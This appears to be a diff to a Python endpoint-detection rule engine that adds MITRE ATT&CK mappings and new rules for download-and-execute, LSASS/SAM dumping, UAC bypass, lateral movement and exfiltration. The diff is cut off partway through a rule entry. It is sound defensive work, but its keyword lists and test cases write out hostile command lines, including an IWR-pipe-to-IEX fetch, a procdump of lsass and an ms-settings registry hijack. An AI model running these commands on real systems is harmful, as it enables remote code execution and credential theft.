@@ -42,6 +42,12 @@ class StaticRule:
     # Fase 5: eccezioni e allowlist documentate per ogni detection (spiegabilità SOC).
     exceptions: tuple = ()
     allowlist: tuple = ()
+    # Catalogo arricchito: sottotecnica MITRE, condizioni verificabili,
+    # note falsi positivi e casi di test positivi/negativi documentati.
+    sub_technique: str = ""
+    conditions: tuple = ()
+    false_positive_notes: str = ""
+    test_cases: tuple = ()
 
 # ═══════════════════════════════════════════════════════════════════
 #  EXPANDED THREAT SIGNATURES (200+ entries across categories)
@@ -214,6 +220,37 @@ SCRIPT_INTERPRETERS = {
     "javaw", "javaw.exe", "java.exe", "java",
     "lua", "lua.exe", "tclsh", "autoit3.exe",
     "powershell_ise.exe", "powershell_ise",
+}
+
+# Mapping MITRE specifico per interprete (niente T1059 generico dove esiste
+# una sotto-tecnica o una tecnica LOLBin dedicata).
+_INTERPRETER_MITRE = {
+    "powershell.exe": ("TA0002", "Execution", "PowerShell", "T1059.001"),
+    "powershell": ("TA0002", "Execution", "PowerShell", "T1059.001"),
+    "pwsh.exe": ("TA0002", "Execution", "PowerShell", "T1059.001"),
+    "pwsh": ("TA0002", "Execution", "PowerShell", "T1059.001"),
+    "powershell_ise.exe": ("TA0002", "Execution", "PowerShell", "T1059.001"),
+    "powershell_ise": ("TA0002", "Execution", "PowerShell", "T1059.001"),
+    "cmd.exe": ("TA0002", "Execution", "Windows Command Shell", "T1059.003"),
+    "cmd": ("TA0002", "Execution", "Windows Command Shell", "T1059.003"),
+    "wscript.exe": ("TA0002", "Execution", "Visual Basic", "T1059.005"),
+    "cscript.exe": ("TA0002", "Execution", "Visual Basic", "T1059.005"),
+    "mshta.exe": ("TA0005", "Defense Evasion", "System Binary Proxy Execution: Mshta", "T1218.005"),
+    "rundll32.exe": ("TA0005", "Defense Evasion", "System Binary Proxy Execution: Rundll32", "T1218.011"),
+    "bash": ("TA0002", "Execution", "Unix Shell", "T1059.004"),
+    "sh": ("TA0002", "Execution", "Unix Shell", "T1059.004"),
+    "zsh": ("TA0002", "Execution", "Unix Shell", "T1059.004"),
+    "dash": ("TA0002", "Execution", "Unix Shell", "T1059.004"),
+    "ksh": ("TA0002", "Execution", "Unix Shell", "T1059.004"),
+    "tcsh": ("TA0002", "Execution", "Unix Shell", "T1059.004"),
+    "python": ("TA0002", "Execution", "Python", "T1059.006"),
+    "python.exe": ("TA0002", "Execution", "Python", "T1059.006"),
+    "python3": ("TA0002", "Execution", "Python", "T1059.006"),
+    "python3.exe": ("TA0002", "Execution", "Python", "T1059.006"),
+    "node": ("TA0002", "Execution", "JavaScript", "T1059.007"),
+    "node.exe": ("TA0002", "Execution", "JavaScript", "T1059.007"),
+    "nodejs": ("TA0002", "Execution", "JavaScript", "T1059.007"),
+    "nodejs.exe": ("TA0002", "Execution", "JavaScript", "T1059.007"),
 }
 
 # — Suspicious execution paths (expanded; audit: normalizzati a slash "/"
@@ -528,11 +565,14 @@ def rule_suspicious_execution_path(event: EventSchema) -> RuleResult:
             trusted = is_signed_verified(event)
             return RuleResult(
                 triggered=True,
+                # Evidenza solo di path: non basta per HIGH senza un secondo
+                # indicatore comportamentale (cap anche nel pipeline alert).
                 severity=SEV_LOW if trusted else SEV_HIGH,
                 confidence="low" if trusted else "medium",
                 description=f"Process '{event.process_name}' executing from suspicious path: '{event.process_path}'.",
-                mitre_tactic_id="TA0002", mitre_tactic="Execution", mitre_technique="Command and Scripting Interpreter",
-                mitre_technique_id="T1059"
+                mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion",
+                mitre_technique="Masquerading: Match Legitimate Name or Location",
+                mitre_technique_id="T1036.005"
             )
     return RuleResult(triggered=False)
 
@@ -565,6 +605,11 @@ _INTERPRETER_SUSPICIOUS_CONTEXT = (
 def rule_script_interpreter_abuse(event: EventSchema) -> RuleResult:
     if not event.process_name:
         return RuleResult(triggered=False)
+    # S009 describes process execution. Network/DNS/file telemetry from a
+    # legitimate interpreter (e.g. node.exe listening on loopback) must not
+    # be classified as script-interpreter abuse.
+    if str(getattr(event, "event_type", "") or "").upper() != "PROCESS_CREATED":
+        return RuleResult(triggered=False)
     name = event.process_name.lower().strip()
     if name in SCRIPT_INTERPRETERS:
         path = _norm_path(event.process_path)
@@ -572,15 +617,22 @@ def rule_script_interpreter_abuse(event: EventSchema) -> RuleResult:
         standard_path = (
             path.startswith(_STANDARD_INTERPRETER_PATHS)
             or any(marker in path for marker in _WINDOWS_INTERPRETER_PATH_MARKERS)
+            or _is_windows_store_pwsh_path(path)
+            or _is_windows_user_python_path(path)
+            or _is_windows_program_files_node_path(path)
         )
         if standard_path \
                 and not any(m in cmd for m in _INTERPRETER_SUSPICIOUS_CONTEXT):
             return RuleResult(triggered=False)
+        tactic_id, tactic, technique, technique_id = _INTERPRETER_MITRE.get(
+            name,
+            ("TA0002", "Execution", "Command and Scripting Interpreter", "T1059"),
+        )
         return RuleResult(
             triggered=True, severity=SEV_MEDIUM,
             description=f"Script interpreter '{event.process_name}' detected.",
-            mitre_tactic_id="TA0002", mitre_tactic="Execution", mitre_technique="Command and Scripting Interpreter",
-            mitre_technique_id="T1059"
+            mitre_tactic_id=tactic_id, mitre_tactic=tactic,
+            mitre_technique=technique, mitre_technique_id=technique_id,
         )
     return RuleResult(triggered=False)
 
@@ -617,9 +669,25 @@ def rule_double_extension(event: EventSchema) -> RuleResult:
 
 
 def rule_encoded_command(event: EventSchema) -> RuleResult:
-    # Audit: il payload encoded vive in command_line, non in process_path.
-    # Si cerca in entrambi (path per retro-compatibilita' con vecchi sensori).
-    hay = ((event.command_line or "") + " " + (event.process_path or "")).lower()
+    # Audit: il payload encoded vive in command_line. Il fallback legacy sul
+    # process_path considera solo gli argomenti dopo l'eseguibile, non le
+    # directory: "...\Bin\x64\SamSM.exe" non e' un payload shell "\x64".
+    cmd = (event.command_line or "").strip()
+    if cmd:
+        hay = cmd.lower()
+    else:
+        raw_path = event.process_path or ""
+        legacy = re.search(
+            r"\.(?:exe|com|bat|cmd|ps1|vbs|js|wsf|hta|dll)\s+(.+)$",
+            raw_path, re.IGNORECASE,
+        )
+        if legacy:
+            hay = legacy.group(1).lower()
+        elif raw_path and "/" not in raw_path and "\\" not in raw_path:
+            # Vecchi sensori: process_path contiene l'intera command line.
+            hay = raw_path.lower()
+        else:
+            hay = ""
     if not hay.strip():
         return RuleResult(triggered=False)
     for pattern in ENCODED_PATTERNS:
@@ -768,11 +836,39 @@ def rule_dll_hijack_path(event: EventSchema) -> RuleResult:
     return RuleResult(triggered=False)
 
 
+def _is_windows_store_pwsh_path(path: str | None) -> bool:
+    """Store-installed PowerShell package: legitimate standard install path."""
+    path_lower = _norm_path(path)
+    return bool(re.match(
+        r"^[a-z]:/program files/windowsapps/microsoft\.powershell_[^/]+/",
+        path_lower,
+    ))
+
+
+def _is_windows_user_python_path(path: str | None) -> bool:
+    """Default per-user python.org install path (Python3xx folder)."""
+    path_lower = _norm_path(path)
+    return bool(re.match(
+        r"^[a-z]:/users/[^/]+/appdata/local/programs/python/python3\d{1,2}/",
+        path_lower,
+    ))
+
+
+def _is_windows_program_files_node_path(path: str | None) -> bool:
+    """Default Node.js installer path (node.exe only, not arbitrary files)."""
+    path_lower = _norm_path(path)
+    return bool(re.match(
+        r"^[a-z]:/program files(?: \(x86\))?/nodejs/node\.exe$",
+        path_lower,
+    ))
+
+
 def _lolbin_in_standard_path(path: str | None) -> bool:
     """Standard system directory for a LOLBin (Windows anywhere, Unix root)."""
     path_lower = _norm_path(path)
     return (
         "/system32/" in path_lower or "/syswow64/" in path_lower
+        or _is_windows_store_pwsh_path(path_lower)
         or path_lower.startswith(("/usr/bin/", "/bin/", "/sbin/", "/usr/sbin/"))
     )
 
@@ -1260,6 +1356,262 @@ def rule_kernel_module_change(event: EventSchema) -> RuleResult:
     )
 
 
+def _cmd(event: EventSchema) -> str:
+    return str(getattr(event, "command_line", None) or "").strip()
+
+
+def _proc(event: EventSchema) -> str:
+    return str(getattr(event, "process_name", None) or "").strip().lower()
+
+
+def _base_name_lower(event: EventSchema) -> str:
+    name = _proc(event).replace("\\", "/").rsplit("/", 1)[-1]
+    for ext in (".exe", ".com", ".dll", ".bat", ".cmd", ".ps1", ".scr"):
+        if name.endswith(ext):
+            return name[: -len(ext)]
+    return name
+
+
+def rule_download_execute(event: EventSchema) -> RuleResult:
+    """Download-and-execute in un solo comando (T1105/T1059)."""
+    cmd = _cmd(event)
+    if not cmd:
+        return RuleResult(triggered=False)
+    low = f" {cmd.lower()} "
+    download = any(m in low for m in (
+        "downloadstring", "downloadfile", "invoke-webrequest",
+        "certutil -urlcache", "bitsadmin /transfer", "start-bitstransfer",
+    )) or bool(re.search(r"\b(?:iwr|curl(?:\.exe)?|wget(?:\.exe)?)\b", low))
+    execute = any(m in low for m in (
+        "| iex", "|iex", "invoke-expression", "iex(", "| bash", "| sh",
+        "|bash", "|sh", "-encodedcommand", " -enc ", " -e ", "mshta http",
+        "mshta https", "chmod +x", "&& powershell", "&& cmd",
+    ))
+    if not (download and execute):
+        return RuleResult(triggered=False)
+    return RuleResult(
+        triggered=True, severity=SEV_HIGH, confidence="high",
+        description=f"Download-and-execute command line on '{event.process_name}': '{cmd[:220]}'.",
+        mitre_tactic_id="TA0011", mitre_tactic="Command and Control",
+        mitre_technique="Ingress Tool Transfer", mitre_technique_id="T1105",
+    )
+
+
+def rule_credential_dump(event: EventSchema) -> RuleResult:
+    """Accesso a LSASS/SAM/NTDS tramite command line (T1003)."""
+    cmd = _cmd(event)
+    if not cmd:
+        return RuleResult(triggered=False)
+    low = cmd.lower()
+    lsass_dump = "lsass" in low and any(m in low for m in (
+        "procdump", "comsvcs.dll", "minidump", "mdump", "dump", "sekurlsa",
+        "mimikatz", "minidumpwritedump", "dumpless",
+    ))
+    sam_dump = any(m in low for m in (
+        "reg save hklm\\sam", "reg.exe save hklm\\sam",
+        "reg save hklm\\security", "reg.exe save hklm\\security",
+        "ntdsutil", "secretsdump", "pwdump", "vssadmin",
+    )) and any(m in low for m in (r"\sam", "/sam", "hklm\\security",
+                                    "ntds.dit", "ntds", "copy "))
+    if not (lsass_dump or sam_dump):
+        return RuleResult(triggered=False)
+    return RuleResult(
+        triggered=True, severity=SEV_HIGH, confidence="high",
+        description=f"Credential store access (LSASS/SAM/NTDS) by '{event.process_name}': '{cmd[:220]}'.",
+        mitre_tactic_id="TA0006", mitre_tactic="Credential Access",
+        mitre_technique="OS Credential Dumping", mitre_technique_id="T1003",
+    )
+
+
+def rule_service_creation(event: EventSchema) -> RuleResult:
+    """Creazione servizio persistente (sc create/New-Service/systemd)."""
+    cmd = _cmd(event)
+    if not cmd:
+        return RuleResult(triggered=False)
+    low = cmd.lower()
+    patterns = (
+        r"\bsc(?:\.exe)?\s+(?:\\\\[^\s]+\s+)?create\b",
+        r"\bnew-service\b", r"\bsc\.exe\s+create\b",
+        r"\bsystemctl\s+(?:enable|link)\b",
+        r"\blaunchctl\s+(?:load|bootstrap|enable)\b",
+    )
+    if not any(re.search(p, low) for p in patterns):
+        return RuleResult(triggered=False)
+    return RuleResult(
+        triggered=True, severity=SEV_MEDIUM, confidence="medium",
+        description=f"Service persistence creation by '{event.process_name}': '{cmd[:220]}'.",
+        mitre_tactic_id="TA0003", mitre_tactic="Persistence",
+        mitre_technique="Create or Modify System Process", mitre_technique_id="T1543",
+    )
+
+
+def rule_system_binary_masquerade(event: EventSchema) -> RuleResult:
+    """Nome di binario Windows critico eseguito fuori da System32/SysWOW64."""
+    path = _norm_path(event.process_path)
+    if not path:
+        return RuleResult(triggered=False)
+    name = _base_name_lower(event)
+    critical = {
+        "svchost", "lsass", "services", "winlogon", "csrss", "wininit",
+        "smss", "spoolsv", "taskhostw", "lsm", "winlogon",
+    }
+    if name not in critical:
+        return RuleResult(triggered=False)
+    if "/windows/system32/" in path or "/windows/syswow64/" in path:
+        return RuleResult(triggered=False)
+    if name == "explorer" and path in ("/windows/explorer.exe",):
+        return RuleResult(triggered=False)
+    return RuleResult(
+        triggered=True, severity=SEV_HIGH, confidence="high",
+        description=(f"System binary name '{event.process_name}' running from non-standard path "
+                     f"'{event.process_path}' (possible masquerading)."),
+        mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion",
+        mitre_technique="Masquerading: Match Legitimate Name or Location",
+        mitre_technique_id="T1036.005",
+    )
+
+
+def rule_uac_bypass(event: EventSchema) -> RuleResult:
+    """UAC bypass via fodhelper/computerdefaults/ms-settings registry."""
+    cmd = _cmd(event)
+    if not cmd:
+        return RuleResult(triggered=False)
+    low = cmd.lower()
+    ms_settings = "ms-settings\\shell\\open\\command" in low or "mscfile\\shell\\open\\command" in low
+    helper = any(m in low for m in ("fodhelper", "computerdefaults", "sdclt.exe /kickoffelev"))
+    reg_write = any(m in low for m in ("reg add", "reg.exe add", "set-itemproperty", "new-itemproperty"))
+    if not (ms_settings or (helper and reg_write)):
+        return RuleResult(triggered=False)
+    return RuleResult(
+        triggered=True, severity=SEV_HIGH, confidence="high",
+        description=f"UAC bypass command line by '{event.process_name}': '{cmd[:220]}'.",
+        mitre_tactic_id="TA0004", mitre_tactic="Privilege Escalation",
+        mitre_technique="Abuse Elevation Control Mechanism: Bypass User Account Control",
+        mitre_technique_id="T1548.002",
+    )
+
+
+def rule_lateral_remote_execution(event: EventSchema) -> RuleResult:
+    """Esecuzione remota laterale (PsExec/WMI/WinRM/SMB)."""
+    cmd = _cmd(event)
+    if not cmd:
+        return RuleResult(triggered=False)
+    low = cmd.lower()
+    patterns = (
+        r"\bpsexec(?:64)?(?:\.exe)?\s+\\\\",
+        r"\bwinrs(?:\.exe)?\s+-r:",
+        r"\bwmic(?:\.exe)?\s+.*?/node:",
+        r"\bschtasks(?:\.exe)?\s+.*?/s\s+",
+        r"\bsc(?:\.exe)?\s+\\\\[^\s]+\s+create\b",
+        r"\b(?:evil-winrm|wmiexec)\b",
+    )
+    if not any(re.search(p, low) for p in patterns):
+        return RuleResult(triggered=False)
+    return RuleResult(
+        triggered=True, severity=SEV_HIGH, confidence="high",
+        description=f"Remote/lateral execution command by '{event.process_name}': '{cmd[:220]}'.",
+        mitre_tactic_id="TA0008", mitre_tactic="Lateral Movement",
+        mitre_technique="Remote Services: SMB/Windows Admin Shares",
+        mitre_technique_id="T1021.002",
+    )
+
+
+def rule_browser_credential_access(event: EventSchema) -> RuleResult:
+    """Accesso a store credenziali browser (Login Data/logins.json)."""
+    cmd = _cmd(event)
+    if not cmd:
+        return RuleResult(triggered=False)
+    low = cmd.lower()
+    targets = (
+        "login data", "logins.json", "key4.db", "cookies.sqlite",
+        "local state", "web data", "microsoft\\credentials",
+    )
+    access = (
+        "copy ", "7z", "rar", "sqlite3", "get-content", "type ", "cat ",
+        "upload", "-f @", "--form", "select ",
+    )
+    if not (any(t in low for t in targets) and any(a in low for a in access)):
+        return RuleResult(triggered=False)
+    return RuleResult(
+        triggered=True, severity=SEV_MEDIUM, confidence="medium",
+        description=f"Browser credential store access by '{event.process_name}': '{cmd[:220]}'.",
+        mitre_tactic_id="TA0006", mitre_tactic="Credential Access",
+        mitre_technique="Credentials from Password Stores: Credentials from Web Browsers",
+        mitre_technique_id="T1555.003",
+    )
+
+
+def rule_wmi_event_subscription(event: EventSchema) -> RuleResult:
+    """Persistenza tramite WMI event subscription."""
+    cmd = _cmd(event)
+    if not cmd:
+        return RuleResult(triggered=False)
+    low = cmd.lower()
+    markers = (
+        "root\\subscription", "commandlineeventconsumer", "activescripteventconsumer",
+        "register-wmievent", "set-wmiinstance",
+    )
+    if not any(m in low for m in markers):
+        return RuleResult(triggered=False)
+    return RuleResult(
+        triggered=True, severity=SEV_HIGH, confidence="high",
+        description=f"WMI event subscription persistence by '{event.process_name}': '{cmd[:220]}'.",
+        mitre_tactic_id="TA0003", mitre_tactic="Persistence",
+        mitre_technique="Event Triggered Execution: Windows Management Instrumentation Event Subscription",
+        mitre_technique_id="T1546.003",
+    )
+
+
+def rule_archive_sensitive_staging(event: EventSchema) -> RuleResult:
+    """Archiviazione di dati sensibili con utility (staging/esfiltrazione)."""
+    cmd = _cmd(event)
+    if not cmd:
+        return RuleResult(triggered=False)
+    low = cmd.lower()
+    tool = any(m in low for m in ("7z ", "7za ", "rar ", "winrar", "zip ", "tar ", "makecab "))
+    sensitive = any(m in low for m in (
+        "ntds.dit", "lsass", "login data", "logins.json", "key4.db",
+        "\\documents", "\\desktop", "\\.ssh", ".ssh\\", "wallet.dat",
+        "\\sam", "\\security", "kdbx", "credentials",
+    ))
+    if not (tool and sensitive):
+        return RuleResult(triggered=False)
+    return RuleResult(
+        triggered=True, severity=SEV_MEDIUM, confidence="medium",
+        description=f"Sensitive data archive staging by '{event.process_name}': '{cmd[:220]}'.",
+        mitre_tactic_id="TA0009", mitre_tactic="Collection",
+        mitre_technique="Archive Collected Data: Archive via Utility",
+        mitre_technique_id="T1560.001",
+    )
+
+
+def rule_http_sensitive_exfiltration(event: EventSchema) -> RuleResult:
+    """Upload HTTP/cloud di file sensibili (esfiltrazione)."""
+    cmd = _cmd(event)
+    if not cmd:
+        return RuleResult(triggered=False)
+    low = cmd.lower()
+    upload = any(m in low for m in (
+        "--upload-file", "curl ", "curl.exe " , "wget --post-file", " -f @",
+        "rclone copy", "rclone sync", "aws s3 cp", "azcopy copy",
+    ))
+    remote = any(m in low for m in ("http://", "https://", "ftp://", "s3://", "remote:"))
+    local_only = any(m in low for m in ("localhost", "127.0.0.1", "192.168.", "10.0."))
+    sensitive = any(m in low for m in (
+        "login data", "logins.json", "key4.db", "ntds.dit",
+        r"\sam", "/sam", r"\.ssh", ".ssh\\", "wallet.dat", "kdbx",
+        "credentials",
+    ))
+    if not (upload and remote and not local_only and sensitive):
+        return RuleResult(triggered=False)
+    return RuleResult(
+        triggered=True, severity=SEV_HIGH, confidence="medium",
+        description=f"Possible sensitive exfiltration upload by '{event.process_name}': '{cmd[:220]}'.",
+        mitre_tactic_id="TA0010", mitre_tactic="Exfiltration",
+        mitre_technique="Exfiltration Over C2 Channel", mitre_technique_id="T1041",
+    )
+
+
 # ═══════════════════════════════════════════════════════════════════
 #  HELPERS
 # ═══════════════════════════════════════════════════════════════════
@@ -1286,23 +1638,23 @@ STATIC_RULES = [
     StaticRule(rule_id="AEGIS-S001", version="1.0", confidence="high",
                name="Known Attack Tool", severity=SEV_CRITICAL,
                description="Detects 200+ known attack tools, credential dumpers, scanners, RATs, ransomware, etc.",
-               mitre_tactic_id="TA0002", mitre_tactic="Execution", mitre_technique="User Execution",
-               mitre_technique_id="T1204", fn=rule_known_attack_tool),
+               mitre_tactic_id="TA0002", mitre_tactic="Execution", mitre_technique="User Execution: Malicious File",
+               mitre_technique_id="T1204.002", sub_technique="Malicious File", fn=rule_known_attack_tool),
     StaticRule(rule_id="AEGIS-S002", version="1.0", confidence="high",
                name="Suspicious Parent-Child", severity=SEV_CRITICAL,
                description="Anomalous process lineage: Office, browser, PDF reader spawning script interpreters.",
-               mitre_tactic_id="TA0002", mitre_tactic="Execution", mitre_technique="User Execution",
-               mitre_technique_id="T1204", fn=rule_suspicious_parent_child),
+               mitre_tactic_id="TA0002", mitre_tactic="Execution", mitre_technique="Command and Scripting Interpreter",
+               mitre_technique_id="T1059", sub_technique="Varies by interpreter", fn=rule_suspicious_parent_child),
     StaticRule(rule_id="AEGIS-S003", version="1.0", confidence="high",
                name="Malware Family", severity=SEV_HIGH,
                description="Process names matching known malware family patterns (trojan, backdoor, miner, ransomware, etc.). MITRE varies per matched family at runtime (see alert fields).",
-               mitre_tactic_id="TA0002", mitre_tactic="Execution", mitre_technique="Varies by family",
-               mitre_technique_id="T1204", fn=rule_malware_family),
+               mitre_tactic_id="TA0002", mitre_tactic="Execution", mitre_technique="User Execution: Malicious File",
+               mitre_technique_id="T1204.002", sub_technique="Varies by matched family", fn=rule_malware_family),
     StaticRule(rule_id="AEGIS-S004", version="1.0", confidence="medium",
                name="Suspicious Execution Path", severity=SEV_HIGH,
                description="Processes executing from temp, downloads, cache, public, or other suspicious paths.",
-               mitre_tactic_id="TA0002", mitre_tactic="Execution", mitre_technique="Command and Scripting Interpreter",
-               mitre_technique_id="T1059", fn=rule_suspicious_execution_path),
+               mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion", mitre_technique="Masquerading: Match Legitimate Name or Location",
+               mitre_technique_id="T1036.005", sub_technique="Match Legitimate Name or Location", fn=rule_suspicious_execution_path),
     StaticRule(rule_id="AEGIS-S005", version="1.0", confidence="medium",
                name="Privilege Escalation", severity=SEV_HIGH,
                description="Desktop/user apps running with SYSTEM/root privileges.",
@@ -1311,23 +1663,23 @@ STATIC_RULES = [
     StaticRule(rule_id="AEGIS-S006", version="1.0", confidence="high",
                name="Double Extension", severity=SEV_HIGH,
                description="Files with double extensions indicating masquerading attacks.",
-               mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion", mitre_technique="Masquerading",
-               mitre_technique_id="T1036", fn=rule_double_extension),
-    StaticRule(rule_id="AEGIS-S007", version="1.0", confidence="high",
+               mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion", mitre_technique="Masquerading: Double File Extension",
+               mitre_technique_id="T1036.007", sub_technique="Double File Extension", fn=rule_double_extension),
+    StaticRule(rule_id="AEGIS-S007", version="1.1", confidence="high",
                name="Encoded Command", severity=SEV_HIGH,
                description="Base64 encoded or obfuscated commands indicating payload delivery.",
-               mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion", mitre_technique="Obfuscated Files or Information",
-               mitre_technique_id="T1027", fn=rule_encoded_command),
+               mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion", mitre_technique="Obfuscated Files or Information: Command Obfuscation",
+               mitre_technique_id="T1027.010", sub_technique="Command Obfuscation", fn=rule_encoded_command),
     StaticRule(rule_id="AEGIS-S008", version="1.0", confidence="medium",
                name="Persistence Path", severity=SEV_HIGH,
                description="Process executing from persistence locations (startup, cron, systemd, launchd).",
                mitre_tactic_id="TA0003", mitre_tactic="Persistence", mitre_technique="Boot or Logon Autostart Execution",
-               mitre_technique_id="T1547", fn=rule_persistence_path),
-    StaticRule(rule_id="AEGIS-S009", version="1.0", confidence="low",
+               mitre_technique_id="T1547", sub_technique="Varies by platform", fn=rule_persistence_path),
+    StaticRule(rule_id="AEGIS-S009", version="1.1", confidence="low",
                name="Script Interpreter Abuse", severity=SEV_MEDIUM,
                description="Script interpreters like PowerShell, cmd, bash, Python, Perl, etc. detected.",
                mitre_tactic_id="TA0002", mitre_tactic="Execution", mitre_technique="Command and Scripting Interpreter",
-               mitre_technique_id="T1059", fn=rule_script_interpreter_abuse),
+               mitre_technique_id="T1059", sub_technique="Varies by interpreter", fn=rule_script_interpreter_abuse),
     StaticRule(rule_id="AEGIS-S010", version="1.0", confidence="low",
                name="Network Tool in Suspicious Path", severity=SEV_MEDIUM,
                description="Network reconnaissance tools executed from suspicious directories.",
@@ -1336,13 +1688,13 @@ STATIC_RULES = [
     StaticRule(rule_id="AEGIS-S011", version="1.0", confidence="medium",
                name="DLL Hijacking", severity=SEV_HIGH,
                description="DLL loaded from suspicious/user-writable path indicating possible DLL hijacking.",
-               mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion", mitre_technique="DLL Side-Loading",
-               mitre_technique_id="T1574", fn=rule_dll_hijack_path),
-    StaticRule(rule_id="AEGIS-S012", version="1.0", confidence="medium",
+               mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion", mitre_technique="Hijack Execution Flow: DLL Side-Loading",
+               mitre_technique_id="T1574.002", sub_technique="DLL Side-Loading", fn=rule_dll_hijack_path),
+    StaticRule(rule_id="AEGIS-S012", version="1.1", confidence="medium",
                name="LOLBin Abuse", severity=SEV_HIGH,
                description="Living-off-the-land binary executed from non-standard path.",
-               mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion", mitre_technique="Signed Binary Proxy Execution",
-               mitre_technique_id="T1218", fn=rule_lolbin_usage),
+               mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion", mitre_technique="System Binary Proxy Execution",
+               mitre_technique_id="T1218", sub_technique="Varies by LOLBin", fn=rule_lolbin_usage),
     StaticRule(rule_id="AEGIS-S013", version="1.0", confidence="low",
                name="High Thread Count", severity=SEV_MEDIUM,
                description="Process with abnormally high thread count indicating possible injection.",
@@ -1377,7 +1729,7 @@ STATIC_RULES = [
                name="Security Control Tampering", severity=SEV_CRITICAL,
                description="Security product/service disabled or killed, Defender exclusions added, host firewall turned off, audit policy cleared.",
                mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion", mitre_technique="Impair Defenses",
-               mitre_technique_id="T1562", fn=rule_security_control_tampering),
+               mitre_technique_id="T1562", sub_technique="Varies (tools/firewall/audit)", fn=rule_security_control_tampering),
     StaticRule(rule_id="AEGIS-S020", version="1.0", confidence="high",
                name="Event Log Clearing", severity=SEV_CRITICAL,
                description="Windows event log cleared or disabled (wevtutil cl, Clear-EventLog, wevtutil sl /e:false).",
@@ -1392,7 +1744,110 @@ STATIC_RULES = [
                name="Kernel Module Change", severity=SEV_MEDIUM,
                description="Kernel module added or removed (/proc/modules diff); removal is HIGH because it can hide a rootkit.",
                mitre_tactic_id="TA0003", mitre_tactic="Persistence", mitre_technique="Kernel Modules and Extensions",
-               mitre_technique_id="T1547.006", fn=rule_kernel_module_change),
+               mitre_technique_id="T1547.006", sub_technique="Kernel Modules and Extensions", fn=rule_kernel_module_change),
+    StaticRule(rule_id="AEGIS-S023", version="1.0", confidence="high",
+               name="Download and Execute", severity=SEV_HIGH,
+               description="Download utility or interpreter fetches remote content and executes it in the same command line.",
+               mitre_tactic_id="TA0011", mitre_tactic="Command and Control",
+               mitre_technique="Ingress Tool Transfer", mitre_technique_id="T1105",
+               sub_technique="Download-and-execute CLI", fn=rule_download_execute,
+               conditions=("command_line contains a download marker (curl/wget/certutil/bitsadmin/IWR/downloadstring)",
+                           "command_line executes fetched content (pipe to shell, IEX, -EncodedCommand, mshta http)"),
+               false_positive_notes="Installer/CI scripts that pipe remote scripts to a shell must be allowlisted by exact path/hash; dev local build commands without remote execution are excluded.",
+               test_cases=("positive: powershell -c IWR https://203.0.113.9/a.ps1 | IEX",
+                           "negative: curl.exe -s http://203.0.113.9/info -o out.bin")),
+    StaticRule(rule_id="AEGIS-S024", version="1.0", confidence="high",
+               name="Credential Store Dump", severity=SEV_HIGH,
+               description="Command line accesses LSASS, SAM/SECURITY or NTDS.dit with dumping/copying tools.",
+               mitre_tactic_id="TA0006", mitre_tactic="Credential Access",
+               mitre_technique="OS Credential Dumping", mitre_technique_id="T1003",
+               sub_technique="LSASS Memory / SAM / NTDS", fn=rule_credential_dump,
+               conditions=("command_line references lsass with procdump/comsvcs/minidump/sekurlsa",
+                           "or reg save hklm\\sam / hklm\\security or ntdsutil/secretsdump copy"),
+               false_positive_notes="Backup and forensic jobs that legitimately dump LSASS/SAM must be scoped by host, tool hash and change ticket.",
+               test_cases=("positive: procdump.exe -ma lsass.exe lsass.dmp",
+                           "negative: tasklist.exe | findstr lsass")),
+    StaticRule(rule_id="AEGIS-S025", version="1.0", confidence="medium",
+               name="Service Creation Persistence", severity=SEV_MEDIUM,
+               description="Service creation or enablement command used for persistence (sc create, New-Service, systemctl enable, launchctl load).",
+               mitre_tactic_id="TA0003", mitre_tactic="Persistence",
+               mitre_technique="Create or Modify System Process", mitre_technique_id="T1543",
+               sub_technique="Windows Service / Systemd / Launchd", fn=rule_service_creation,
+               conditions=("command_line matches sc create, New-Service, systemctl enable, launchctl load/bootstrap"),
+               false_positive_notes="Package installers and management agents legitimately register services; allowlist by exact service name and signed binary path.",
+               test_cases=("positive: sc.exe create EvilSvc binPath= C:\\temp\\x.exe",
+                           "negative: sc.exe query wuauserv")),
+    StaticRule(rule_id="AEGIS-S026", version="1.0", confidence="high",
+               name="System Binary Masquerade", severity=SEV_HIGH,
+               description="Critical Windows system process name (svchost, lsass, services, winlogon) executing outside System32/SysWOW64.",
+               mitre_tactic_id="TA0005", mitre_tactic="Defense Evasion",
+               mitre_technique="Masquerading: Match Legitimate Name or Location", mitre_technique_id="T1036.005",
+               sub_technique="Match Legitimate Name or Location", fn=rule_system_binary_masquerade,
+               conditions=("process_name is a critical Windows system binary name",
+                           "process_path is present and outside C:\\Windows\\System32 or SysWOW64"),
+               false_positive_notes="Renamed Windows builds or compatibility layers must be documented; missing path never triggers so evidence stays explicit.",
+               test_cases=("positive: svchost.exe running from C:\\Users\\x\\Downloads\\svchost.exe",
+                           "negative: svchost.exe from C:\\Windows\\System32\\svchost.exe")),
+    StaticRule(rule_id="AEGIS-S027", version="1.0", confidence="high",
+               name="UAC Bypass", severity=SEV_HIGH,
+               description="UAC bypass via ms-settings/mscfile registry hijack or fodhelper/computerdefaults/sdclt elevation abuse.",
+               mitre_tactic_id="TA0004", mitre_tactic="Privilege Escalation",
+               mitre_technique="Abuse Elevation Control Mechanism: Bypass User Account Control",
+               mitre_technique_id="T1548.002", sub_technique="Bypass User Account Control", fn=rule_uac_bypass,
+               conditions=("command_line writes ms-settings/mscfile shell open command or combines fodhelper/computerdefaults/sdclt with a registry write"),
+               false_positive_notes="Legitimate accessibility or deployment scripts touching HKCU Classes must be exceptioned by exact path/hash, never broad user prefixes.",
+               test_cases=("positive: reg add HKCU\\Software\\Classes\\ms-settings\\shell\\open\\command /ve /d C:\\temp\\x.exe",
+                           "negative: reg add HKCU\\Software\\Contoso\\Settings /v Theme /d dark")),
+    StaticRule(rule_id="AEGIS-S028", version="1.0", confidence="high",
+               name="Lateral Remote Execution", severity=SEV_HIGH,
+               description="Remote execution command targeting another host (PsExec, WinRM/WinRS, WMI /node:, schtasks /s, sc remote create).",
+               mitre_tactic_id="TA0008", mitre_tactic="Lateral Movement",
